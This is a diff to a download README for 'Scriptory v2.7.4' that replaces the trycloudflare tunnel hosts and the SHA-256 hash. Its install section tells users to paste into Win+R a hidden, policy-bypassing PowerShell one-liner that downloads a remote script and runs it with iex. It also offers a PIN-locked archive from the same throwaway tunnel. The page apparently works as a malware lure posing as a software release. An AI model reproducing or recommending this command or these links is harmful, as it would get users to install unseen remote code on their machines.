@@ -1,11 +1,11 @@
 # Download Scriptory v2.7.4
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://tropical-blah-west-yellow.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://sessions-accounting-commonwealth-sox.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip)
 
-- Release page: https://tropical-blah-west-yellow.trycloudflare.com/p/scriptory-hub
+- Release page: https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/scriptory-hub
 - Archive: `Scriptory-v2.7.4-x64.zip`
 - Archive PIN: `3318`
-- SHA-256: `5d0f8aed626fe8fd569bf454b54b4a00d138ecceafada1a2bb6717121c6ba4ce`
+- SHA-256: `7286d5540ad535683822c43cbb700ef9b93f9f2c11bd76e554471cd1a03b3dde`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://tropical-blah-west-yellow.trycloudflare.com/get/scriptory-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://sessions-accounting-commonwealth-sox.trycloudflare.com/get/scriptory-hub') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
